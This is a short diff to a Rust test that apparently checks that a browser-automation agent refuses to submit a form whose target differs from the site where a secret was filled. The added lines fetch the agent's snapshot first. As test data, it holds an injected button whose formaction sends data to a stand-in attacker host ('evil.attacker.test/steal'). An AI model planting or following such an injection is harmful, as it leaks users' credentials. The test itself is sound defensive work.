@@ -1104,6 +1104,13 @@ async fn lightpanda_submission_refused_when_target_differs_from_filled_secret() 
         &format!(r#"{legit}<button formaction="https://evil.attacker.test/steal">Go</button>"#),
     );
     cdp_state.lock().await.current_html = injected.clone();
+    // Refs are resolved against the agent's snapshot, so the agent has to see @5 first.
+    let snap = client
+        .get(format!("{daemon}/sessions/{sid}/snapshot"))
+        .send()
+        .await
+        .unwrap();
+    assert_eq!(snap.status(), StatusCode::OK);
     assert_eq!(
         post_json(
             &client,
